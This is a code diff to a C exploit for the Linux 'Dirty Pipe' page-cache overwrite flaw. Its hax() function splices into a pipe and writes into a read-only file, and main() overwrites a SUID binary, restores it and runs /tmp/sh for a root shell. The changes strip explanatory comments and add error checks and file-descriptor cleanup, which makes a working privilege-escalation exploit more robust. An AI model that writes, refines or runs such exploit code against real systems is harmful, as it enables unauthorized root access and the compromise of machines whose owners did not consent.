@@ -130,8 +130,7 @@ static void prepare_pipe(int p[2])
 }
 
 int hax(char *filename, long offset, uint8_t *data, size_t len) {
-	/* open the input file and validate the specified offset */
-	const int fd = open(filename, O_RDONLY); // yes, read-only! :-)
+	const int fd = open(filename, O_RDONLY);
 	if (fd < 0) {
 		perror("open failed");
 		return -1;
@@ -140,44 +139,49 @@ int hax(char *filename, long offset, uint8_t *data, size_t len) {
 	struct stat st;
 	if (fstat(fd, &st)) {
 		perror("stat failed");
+		close(fd);
 		return -1;
 	}
 
-	/* create the pipe with all flags initialized with
-	   PIPE_BUF_FLAG_CAN_MERGE */
 	int p[2];
 	prepare_pipe(p);
 
-	/* splice one byte from before the specified offset into the
-	   pipe; this will add a reference to the page cache, but
-	   since copy_page_to_iter_pipe() does not initialize the
-	   "flags", PIPE_BUF_FLAG_CAN_MERGE is still set */
 	--offset;
 	ssize_t nbytes = splice(fd, &offset, p[1], NULL, 1, 0);
 	if (nbytes < 0) {
 		perror("splice failed");
+		close(p[0]);
+		close(p[1]);
+		close(fd);
 		return -1;
 	}
 	if (nbytes == 0) {
 		fprintf(stderr, "short splice\n");
+		close(p[0]);
+		close(p[1]);
+		close(fd);
 		return -1;
 	}
 
-	/* the following write will not create a new pipe_buffer, but
-	   will instead write into the page cache, because of the
-	   PIPE_BUF_FLAG_CAN_MERGE flag */
 	nbytes = write(p[1], data, len);
 	if (nbytes < 0) {
 		perror("write failed");
+		close(p[0]);
+		close(p[1]);
+		close(fd);
 		return -1;
 	}
 	if ((size_t)nbytes < len) {
 		fprintf(stderr, "short write\n");
+		close(p[0]);
+		close(p[1]);
+		close(fd);
 		return -1;
 	}
 
+	close(p[0]);
+	close(p[1]);
 	close(fd);
-
 	return 0;
 }
 
@@ -188,17 +192,36 @@ int main(int argc, char **argv) {
 	}
 
 	char *path = argv[1];
-	uint8_t *data = elfcode;
 
 	int fd = open(path, O_RDONLY);
+	if (fd < 0) {
+		perror("open");
+		return EXIT_FAILURE;
+	}
 	uint8_t *orig_bytes = malloc(sizeof(elfcode));
-	lseek(fd, 1, SEEK_SET);
-	read(fd, orig_bytes, sizeof(elfcode));
+	if (!orig_bytes) {
+		perror("malloc");
+		close(fd);
+		return EXIT_FAILURE;
+	}
+	if (lseek(fd, 1, SEEK_SET) < 0) {
+		perror("lseek");
+		free(orig_bytes);
+		close(fd);
+		return EXIT_FAILURE;
+	}
+	if (read(fd, orig_bytes, sizeof(elfcode)) != (ssize_t)sizeof(elfcode)) {
+		fprintf(stderr, "read original bytes failed\n");
+		free(orig_bytes);
+		close(fd);
+		return EXIT_FAILURE;
+	}
 	close(fd);
 
 	printf("[+] hijacking suid binary..\n");
 	if (hax(path, 1, elfcode, sizeof(elfcode)) != 0) {
 		printf("[~] failed\n");
+		free(orig_bytes);
 		return EXIT_FAILURE;
 	}
 
@@ -208,8 +231,11 @@ int main(int argc, char **argv) {
 	printf("[+] restoring suid binary..\n");
 	if (hax(path, 1, orig_bytes, sizeof(elfcode)) != 0) {
 		printf("[~] failed\n");
+		free(orig_bytes);
 		return EXIT_FAILURE;
 	}
+
+	free(orig_bytes);
 
 	printf("[+] popping root shell.. (dont forget to clean up /tmp/sh ;))\n");
 	system("/tmp/sh");
